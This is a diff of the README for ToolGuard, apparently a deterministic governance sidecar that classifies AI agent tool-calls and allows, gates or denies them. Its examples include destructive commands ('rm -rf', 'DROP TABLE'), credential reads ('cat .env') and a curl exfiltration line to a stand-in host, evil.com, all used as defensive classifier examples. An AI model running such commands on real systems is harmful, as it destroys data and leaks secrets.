@@ -2,69 +2,96 @@
 
 > **"Text guardrails didn't fail — execution governance was missing."**
 
-ToolGuard is a **deterministic, framework-agnostic tool-call governance sidecar**.
-It sits between any agent runtime and its tool/MCP servers, intercepts each
-tool-call, classifies the action on a risk taxonomy, evaluates policy, and
-returns **allow / require-approval / deny** with a typed reason.
+[![License](https://img.shields.io/badge/license-Apache%202.0-blue.svg)](LICENSE)
+[![Python](https://img.shields.io/badge/python-3.10%2B-blue)](https://www.python.org/)
+[![Tests](https://img.shields.io/badge/tests-342%20passed-brightgreen)](https://github.com/toolguard/toolguard/actions)
 
-NeMo and Llama Guard look at *text*.  ToolGuard looks at what the tool will
-actually *do* — and it does so on structured arguments, not natural-language
-prompts.  Enforcement is out-of-process.  Every decision is recorded in a
-hash-chained, tamper-evident append-only ledger.
+**ToolGuard is a deterministic, framework-agnostic tool-call governance sidecar.**
+It sits between any AI agent runtime and its tool/MCP servers, intercepts each
+tool-call before execution, classifies the action on a compact risk taxonomy,
+evaluates policy, and returns **allow / require-approval / deny** — enforced on
+structured arguments, not natural-language prompts.
 
-**FAIL-CLOSED by default.**  If ToolGuard cannot confidently parse and classify
-a tool-call — regardless of schema — it denies the call.  A governance tool
-that fails open is worse than useless.
-
-## Supported Tool-Call Schemas
-
-ToolGuard normalizes all major AI agent tool-call conventions into a single
-canonical form before classification:
-
-| Schema        | Format                                                                 |
-|---------------|------------------------------------------------------------------------|
-| MCP / generic | `{"tool"\|"name": str, "arguments"\|"input"\|"args"\|"parameters": dict}` |
-| OpenAI        | `{"function": {"name": str, "arguments": <JSON string>}}`              |
-| OpenAI (flat) | `{"arguments": <JSON string>}`                                          |
-| Anthropic     | `{"name": str, "input": dict}`                                         |
-
-Unknown or malformed schemas are **denied immediately** — ToolGuard fails
-closed, never open.
+NeMo Guardrails and Llama Guard look at *text*. ToolGuard looks at what the
+tool will actually *do*. It normalizes arguments, strips obfuscation attempts,
+and makes a deterministic policy decision **before the tool server ever receives
+the call**. Enforcement is out-of-process, fail-closed by default, and every
+decision is written to a hash-chained, tamper-evident append-only ledger.
 
 ---
 
 ## Why
 
-In 2024–2025, multiple AI agent runtimes suffered production data-loss
-incidents where an agent issued `DROP TABLE`, `rm -rf`, or `git push --force`
-and the text guardrail saw a harmless-looking sentence.  The guardrail was
-working as designed — it was checking the wrong thing.
+In 2024–2025, multiple AI agent runtimes suffered production data-loss incidents
+where an agent issued `DROP TABLE`, `rm -rf`, or `git push --force` and the text
+guardrail saw a harmless-looking sentence. The guardrail was working as designed —
+it was checking the wrong thing.
 
-ToolGuard solves this at the execution layer.  It normalizes tool-call arguments
-(stripping comments, escaping tricks, whitespace obfuscation), classifies the
-action on a deterministic risk taxonomy, and enforces policy **before the tool
-server ever receives the call**.
+ToolGuard solves this at the execution layer. It normalizes tool-call arguments
+(stripping SQL comments, shell escaping tricks, whitespace obfuscation), classifies
+the action deterministically, and enforces policy **before execution**.
 
 ---
 
 ## Quickstart
 
+### CLI (30 seconds)
+
 ```bash
 pip install toolguard
+
+# Check a read-only tool-call — ALLOW
+toolguard check '{"tool":"shell","arguments":{"cmd":"ls"}}'
+
+# Check a destructive tool-call — DENY (fail-closed with AutoDeny)
+toolguard check '{"tool":"database","arguments":{"query":"DROP TABLE users"}}'
+
+# Check with Rego policy
+toolguard check --policy rego:policies/default.rego \
+  '{"tool":"shell","arguments":{"cmd":"rm -rf /important/data"}}'
+
+# JSON output with exit codes (0=ALLOW, 1=REQUIRE_APPROVAL, 2=DENY)
+toolguard check --json --exit-code \
+  '{"tool":"database","arguments":{"query":"SELECT 1"}}'
+
+# Verify ledger integrity
+toolguard verify-ledger ./decisions.ldg
 ```
 
+### MCP Proxy (govern any MCP server)
+
+```bash
+# Wrap an existing MCP server — every tool-call is intercepted
+toolguard serve --upstream 'python3 my_mcp_server.py'
+
+# Connect to a remote MCP server via HTTP
+toolguard serve --upstream http://localhost:8000/mcp
+
+# With a specific approval broker
+toolguard serve --upstream 'python3 my_server.py' --approve cli
+```
+
+### Docker
+
+```bash
+docker build -t toolguard .
+docker run --rm toolguard toolguard check '{"tool":"shell","arguments":{"cmd":"ls"}}'
+docker run --rm toolguard toolguard verify-ledger /ledger/decisions.ldg
+```
+
+### Python API
+
 ```python
-from toolguard.gateway import evaluate
-import asyncio
+from toolguard import Guard
 
-# An agent issues a destructive command
-call = {"tool": "shell", "arguments": {"cmd": "rm -rf /important/data"}}
+guard = Guard()
+decision = await guard.evaluate(
+    {"tool": "shell", "arguments": {"cmd": "rm -rf /important/data"}}
+)
 
-decision = asyncio.run(evaluate(call))
-
-print(decision.action)       # DecisionAction.REQUIRE_APPROVAL
+print(decision.action)       # DecisionAction.DENY (AutoDeny default)
 print(decision.risk_class)   # RiskClass.DESTRUCTIVE
-print(decision.reason)       # "destructive action requires human approval: 'rm -rf /important/data'"
+print(decision.reason)       # "destructive action requires human approval: 'rm -rf /important/data' (approval denied — no human available)"
 ```
 
 The agent runtime checks `decision.action` and either executes, awaits human
@@ -72,121 +99,93 @@ approval, or rejects — before the tool server is touched.
 
 ---
 
-## The Five Risk Classes
-
-Every tool-call is classified into exactly one class.  Classification is
-deterministic — same input always produces the same class, no ML drift.
-
-| Class                 | Description                                             | Example                               |
-|-----------------------|---------------------------------------------------------|---------------------------------------|
-| `READ_ONLY`           | No side effects, no data access beyond the call         | `ls`, `SELECT`, `cat`                 |
-| `REVERSIBLE_WRITE`    | Writes that can be rolled back                          | `INSERT`, `UPDATE`, `git commit`      |
-| `DESTRUCTIVE`         | Irreversible operations                                 | `DROP TABLE`, `rm -rf`, `git push -f` |
-| `CREDENTIAL_TOUCHING` | Reads or modifies secrets, tokens, env files            | `cat .env`, `env \| grep SECRET`      |
-| `EXFILTRATION`        | Sends data outside the trust boundary                   | `curl -d @data https://evil.com`      |
-
-Severity ordering: `EXFILTRATION > CREDENTIAL_TOUCHING > DESTRUCTIVE > REVERSIBLE_WRITE > READ_ONLY`.
-When a call matches multiple classes (e.g. reads credentials AND exfiltrates),
-the highest-severity class wins.
-
----
-
-## Default Policy
-
-ToolGuard ships with **two equivalent policy engines** that produce identical
-decisions (verified by the differential test gate):
-
-| Engine         | Description                                         |
-|----------------|-----------------------------------------------------|
-| **Builtin**    | Pure-Python rule list (zero dependencies). Default. |
-| **Rego**       | Policy-as-code via a ``.rego`` file. Evaluated with |
-|                | ``opa eval`` if available, or a built-in parser.    |
-
-The built-in rules (either engine):
-
-| Rule                          | Risk Class          | Action              |
-|-------------------------------|---------------------|---------------------|
-| `deny-exfiltration`           | EXFILTRATION        | **DENY**            |
-| `deny-credential-touching`    | CREDENTIAL_TOUCHING | **DENY**            |
-| `require-approval-destructive`| DESTRUCTIVE         | REQUIRE_APPROVAL    |
-| `allow-reversible-write`      | REVERSIBLE_WRITE    | ALLOW               |
-| `allow-read-only`             | READ_ONLY           | ALLOW               |
-
-### Switching to Rego Policy
-
-```python
-from toolguard import Guard, RegoPolicy
-
-guard = Guard(policy=RegoPolicy("policies/default.rego"))
-decision = await guard.evaluate(tool_call)
-```
-
-The Rego policy file (``policies/default.rego``) is the **canonical policy
-document** — it can be validated by any OPA toolchain.  ToolGuard evaluates it
-with ``opa eval`` if OPA is on ``$PATH``, otherwise a built-in parser handles
-the subset of Rego used by governance rules.  The ``builtin==rego`` differential
-test runs the full test corpus through both engines and asserts identical
-decisions for every case.
-
-Custom rules are fully supported with either engine — pass your own ``Rule`` list
-to ``policy.evaluate()`` or author your own ``.rego`` file.
-
-### CLI
-
-```bash
-# Built-in policy (default)
-toolguard check '{"tool":"shell","arguments":{"cmd":"ls"}}'
-
-# Rego policy
-toolguard check --policy rego:policies/default.rego '{"tool":"shell","arguments":{"cmd":"rm -rf /"}}'
-
-# JSON output with exit codes (0=ALLOW, 1=REQUIRE_APPROVAL, 2=DENY)
-toolguard check --json --exit-code '{"tool":"database","arguments":{"query":"SELECT 1"}}'
-```
-
----
-
-## Architecture
+## How It Works
 
 ```
 tool_call (dict)
      │
      ▼
-┌─────────────┐
-│  normalize  │  Canonicalize arguments — strip comments, lower case,
-└──────┬──────┘  collapse whitespace.  Tool-specific quirks absorbed here.
+┌──────────────┐
+│  normalize   │  Canonicalize arguments — strip SQL/shell comments,
+└──────┬───────┘  collapse whitespace, lowercase.  Supports MCP,
+       │          OpenAI, and Anthropic schemas.
+       ▼
+┌──────────────┐
+│    risk      │  Deterministic classification into exactly one of
+└──────┬───────┘  five risk classes.  No ML, no drift, no network calls.
        │
        ▼
-┌─────────────┐
-│    risk     │  Deterministic classification into exactly one RiskClass.
-└──────┬──────┘
+┌──────────────┐
+│   policy     │  Pluggable engine — Builtin (zero-dependency) or
+└──────┬───────┘  Rego (OPA).  Returns ALLOW / REQUIRE_APPROVAL / DENY.
        │
        ▼
-┌─────────────┐
-│   policy    │  Pluggable rule engine — evaluate against ordered rule list.
-└──────┬──────┘
+┌──────────────┐
+│  approval    │  Human-in-the-loop broker (only invoked for
+└──────┬───────┘  REQUIRE_APPROVAL decisions).  AutoDeny by default.
        │
        ▼
-┌─────────────┐
-│   ledger    │  Append-only JSONL with SHA-256 Merkle-Damgård hash chain.
-└──────┬──────┘  Tamper-evident — mutating any record invalidates the chain.
-       │
-       ▼
-   Decision
+┌──────────────┐
+│   ledger     │  Append-only JSONL with SHA-256 Merkle-Damgård
+└──────────────┘  hash chain.  Tamper-evident — mutating any record
+                  invalidates every subsequent hash.
 ```
 
-**Deep module design:** the caller sees one async function (`evaluate()`).
-Five modules, a policy engine, a hash-chained ledger, and (future) OpenTelemetry
-spans are all hidden inside.
+**Deep module design:** the caller sees one async method (`guard.evaluate()`).
+Five internal modules, a pluggable policy engine, three approval brokers, a
+hash-chained ledger, and a minimal Rego parser are all hidden behind it.
 
 ---
 
-## Pluggable Policy: From REQUIRE_APPROVAL to DENY
+## The Five Risk Classes
 
-The default policy requires human approval for destructive actions.  If your
-environment demands a stricter stance, construct custom rules:
+Every tool-call is classified into exactly one class. Classification is
+deterministic — same input always produces the same class.
+
+| Class | Description | Example |
+|---|---|---|
+| `READ_ONLY` | No side effects, no data access beyond the call | `ls`, `SELECT`, `cat` |
+| `REVERSIBLE_WRITE` | Writes that can be rolled back | `INSERT`, `UPDATE`, `git commit` |
+| `DESTRUCTIVE` | Irreversible operations | `DROP TABLE`, `rm -rf`, `git push --force` |
+| `CREDENTIAL_TOUCHING` | Reads or modifies secrets, tokens, env files | `cat .env`, `env \| grep SECRET` |
+| `EXFILTRATION` | Sends data outside the trust boundary | `curl -d @data https://evil.com` |
+
+Severity ordering: `EXFILTRATION > CREDENTIAL_TOUCHING > DESTRUCTIVE > REVERSIBLE_WRITE > READ_ONLY`.
+When a call matches multiple classes, the highest-severity class wins.
+
+---
+
+## Default Policy
+
+ToolGuard ships with two equivalent policy engines (verified by the
+differential test gate — every test case produces identical decisions
+from both engines):
+
+| Engine | Description |
+|---|---|
+| **Builtin** | Pure-Python rule list. Zero dependencies. Default. |
+| **Rego** | Policy-as-code via a `.rego` file. Evaluated with `opa eval` if OPA is on `$PATH`, or a minimal built-in parser otherwise. |
+
+Default rules (both engines):
+
+| Rule | Risk Class | Action |
+|---|---|---|
+| `deny-exfiltration` | EXFILTRATION | **DENY** |
+| `deny-credential-touching` | CREDENTIAL_TOUCHING | **DENY** |
+| `require-approval-destructive` | DESTRUCTIVE | REQUIRE_APPROVAL |
+| `allow-reversible-write` | REVERSIBLE_WRITE | ALLOW |
+| `allow-read-only` | READ_ONLY | ALLOW |
+
+### Switching Policy Engines
 
 ```python
+from toolguard import Guard, RegoPolicy
+
+# Rego (OPA) policy
+guard = Guard(policy=RegoPolicy("policies/default.rego"))
+decision = await guard.evaluate(tool_call)
+
+# Custom rules with BuiltinPolicy (pull from toolguard.policy)
 from toolguard.policy import evaluate as policy_evaluate, Rule
 from toolguard._models import RiskClass
 from toolguard._decision import DecisionAction
@@ -198,74 +197,224 @@ DENY_DESTRUCTIVE = Rule(
     DecisionAction.DENY,
     "destructive action denied: '{command}'",
 )
-
-# Pass custom rules to policy_evaluate(normalized_call, risk, rules=[...])
 ```
 
-See `examples/pocketos_demo.py` for a full end-to-end example with tightened policy.
+Custom rules completely replace the defaults — pass your own list to
+`BuiltinPolicy` or author your own `.rego` file.
+
+---
+
+## Approval Brokers
+
+When policy returns `REQUIRE_APPROVAL`, Guard invokes the configured
+approval broker. The common path (ALLOW/DENY) skips this entirely.
+
+| Broker | Behavior | Use when |
+|---|---|---|
+| **AutoDeny** _(default)_ | Turns every REQUIRE_APPROVAL into DENY | No human wired in — safe by default |
+| **WebhookApproval** | POSTs the decision to an external endpoint for human review | Automated approval pipelines |
+| **CliApproval** | Prompts on the terminal for yes/no | Interactive development/debugging |
+
+```python
+from toolguard import Guard, WebhookApproval, CliApproval
+
+# Webhook-based approval
+guard = Guard(approver=WebhookApproval("https://approvals.example.com"))
+
+# Interactive CLI approval
+guard = Guard(approver=CliApproval())
+```
+
+All brokers are **fail-closed**: timeouts, transport errors, and ambiguous
+responses all result in `ApprovalOutcome.DENIED`.
 
 ---
 
 ## The Decision Ledger
 
-Every `evaluate()` call writes a record to an append-only JSONL ledger:
+Every `guard.evaluate()` call writes a record to an append-only JSONL ledger:
 
 ```json
-{"prev_hash": "27fc68...", "hash": "186b94...", "decision": {...}, "tool_call": {...}, "ts": 1719600000.0}
+{"prev_hash":"27fc68...","hash":"186b94...","decision":{...},"tool_call":{...},"ts":1719600000.0}
 ```
 
-Each record's hash incorporates the previous record's hash — the standard
-Merkle-Damgård construction applied to a linear log.  Mutating any past record
+Each record's hash incorporates the previous record's hash — standard
+Merkle-Damgård construction on a linear log. Mutating any past record
 invalidates every subsequent hash.
 
 ```python
 from toolguard.ledger import Ledger
+
 ledger = Ledger("./decisions.ldg")
-assert ledger.verify_chain()  # True if no tampering detected
+assert ledger.verify_chain()  # True → chain is intact
+```
+
+```bash
+# CLI verification
+toolguard verify-ledger ./decisions.ldg
+# Ledger integrity OK: ./decisions.ldg
 ```
 
 ---
 
-## Usage Patterns
+## Multi-Schema Normalization
 
-### Stateless (one-shot)
+ToolGuard normalizes all major AI agent tool-call conventions. Unknown
+or malformed schemas are **denied immediately** (fail-closed, never open).
 
-```python
-from toolguard.gateway import evaluate
-decision = await evaluate(tool_call, ledger_path="./audit.ldg")
-```
+| Schema | Example |
+|---|---|
+| MCP / generic | `{"tool": "shell", "arguments": {"cmd": "rm -rf /"}}` |
+| OpenAI function-call | `{"function": {"name": "run_shell", "arguments": "{\"cmd\": \"rm -rf /\"}"}}` |
+| OpenAI top-level | `{"arguments": "{\"cmd\": \"rm -rf /\"}"}` |
+| Anthropic | `{"name": "run_shell", "input": {"cmd": "rm -rf /"}}` |
 
-### Stateful (long-lived guard)
+Argument keys recognized: `tool`, `name`, `arguments`, `input`, `args`, `parameters`.
 
-```python
-from toolguard import ToolGuard
-guard = ToolGuard(policy_dir="./policies", ledger_path="./audit.ldg")
-decision = guard.evaluate(tool_call)
-```
+Obfuscation is stripped during normalization — SQL comments (`--`), shell
+comments (`#`), and whitespace tricks are removed so `DrOp   TaBLe  x; -- safe`
+becomes `drop table x;` before classification.
 
 ---
 
-## Demo
+## Framework Integrations
+
+### OpenAI Agents SDK
+
+```python
+from agents import Agent, Runner, function_tool
+from toolguard import Guard
+from toolguard.integrations.openai_agents import guard_tools
+
+@function_tool
+def delete_user(user_id: str) -> str:
+    """Delete a user account."""
+    return f"Deleted {user_id}"
+
+guard = Guard()
+agent = Agent(
+    name="assistant",
+    tools=guard_tools(guard)([delete_user]),
+)
+
+result = await Runner.run(agent, "Delete user 42")
+```
+
+`guard_tools()` wraps every tool with governance checks. If Guard returns DENY
+or REQUIRE_APPROVAL, a `ToolGuardBlockedError` is raised, which the SDK surfaces
+to the model as a tool-call error — the dangerous action never executes.
+
+### MCP (Model Context Protocol)
+
+ToolGuard acts as a transparent MCP proxy — your agent runtime connects to
+ToolGuard, and ToolGuard connects to the real MCP server:
+
+```
+Agent Runtime  ──►  ToolGuard (MCP proxy)  ──►  Real MCP Server
+                       │
+                       ├── normalize → classify → policy → ledger
+                       │
+                       ▼
+                   ALLOW / DENY
+```
+
+```bash
+toolguard serve --upstream 'python3 my_mcp_server.py'
+```
+
+All tool-calls pass through the governance pipeline before reaching the
+upstream server. Blocked calls never reach the real tool.
+
+---
+
+## Comparison
+
+ToolGuard is **out-of-process, argument-level governance** — it operates on the
+structured tool-call payload, not the surrounding natural-language conversation.
+
+| | ToolGuard | NeMo Guardrails | Guardrails-AI | Veto |
+|---|---|---|---|---|
+| **Governs** | Tool-call arguments | Conversation text | Input/output validation | Conversation text |
+| **Architecture** | Out-of-process sidecar | In-process | In-process | In-process / proxy |
+| **Default posture** | Fail-closed | Configurable | Configurable | Configurable |
+| **Policy language** | Rego (OPA) + built-in | Colang (custom DSL) | Python / YAML | Python / YAML |
+| **Deterministic** | Yes (pure-function classifier) | Partially (ML-based rails) | Partially | No (LLM-based) |
+| **Ledger / audit trail** | Yes (hash-chained) | No | No | No |
+| **MCP native** | Yes (proxy server) | No | No | No |
+| **Approval brokers** | Webhook + CLI + AutoDeny | No | No | No |
+| **Obfuscation-resistant** | Yes (comment stripping, normalization) | Partial | Partial | No |
+
+**Key distinction:** NeMo Guardrails, Guardrails-AI, and Veto inspect the
+*text* of the conversation to decide whether an action is safe. ToolGuard
+inspects the *structured tool-call arguments* — the actual command that
+will execute. A text guardrail might approve "clean up old records" while
+ToolGuard blocks the corresponding `DROP TABLE` because it classifies the
+SQL, not the surrounding prose.
+
+ToolGuard is designed to sit *behind* text guardrails — they filter what
+the agent says; ToolGuard filters what the agent **does**.
+
+---
+
+## Architecture
+
+```
+  ┌──────────────────────────────────────────────────────────┐
+  │  Guard.evaluate(tool_call)                                │
+  │                                                           │
+  │  ┌─────────┐  ┌──────┐  ┌────────┐  ┌──────────┐  ┌────┐ │
+  │  │normalize│─►│ risk │─►│ policy │─►│ approval │─►│ldgr│ │
+  │  └─────────┘  └──────┘  └────────┘  └──────────┘  └────┘ │
+  │       │           │          │             │          │   │
+  │   canonical    exactly    ALLOW /        broker     hash- │
+  │   form of       one of   REQUIRE_APPROVAL invoked  chain │
+  │   arguments   5 classes  / DENY       only for    append │
+  │                          (plugin)     APPROVAL           │
+  └──────────────────────────────────────────────────────────┘
+```
+
+### Plugin Architecture
+
+The Guard depends only on two protocols — `PolicyEngine` and `ApprovalBroker` —
+never on concrete implementations:
+
+```
+toolguard.protocols
+    ├── PolicyEngine        ← BuiltinPolicy, RegoPolicy
+    └── ApprovalBroker      ← AutoDeny, WebhookApproval, CliApproval
+```
+
+Add a new policy engine or approval channel by implementing the protocol and
+passing it to `Guard()`.
+
+---
+
+## Full Demo
 
 ```bash
 cd /root/projects/toolguard && python3 examples/pocketos_demo.py
 ```
 
-Reproduces the "agent tries to delete prod DB" class of incidents:
+Reproduces the class of incident where an agent tries to delete production data:
 `DROP TABLE users` and `rm -rf /important/data` are both intercepted and
-DENIED before execution.  The hash-chained ledger is verified.
+classified as DESTRUCTIVE before execution. The hash-chained ledger is
+verified at the end.
 
 ---
 
 ## Development
 
 ```bash
-pip install -e ".[dev]"
-pytest -q          # 305 tests, all green
+pip install -e ".[dev,mcp]"
+python3 -m pytest -q          # 342 tests, all green
+python3 -m pytest --cov=toolguard --cov-report=term-missing
 ```
+
+See [CONTRIBUTING.md](CONTRIBUTING.md) for the full development guide,
+test organization, and pull request process.
 
 ---
 
 ## License
 
-MIT
+ToolGuard is licensed under the Apache License 2.0. See [LICENSE](LICENSE) for the full text.
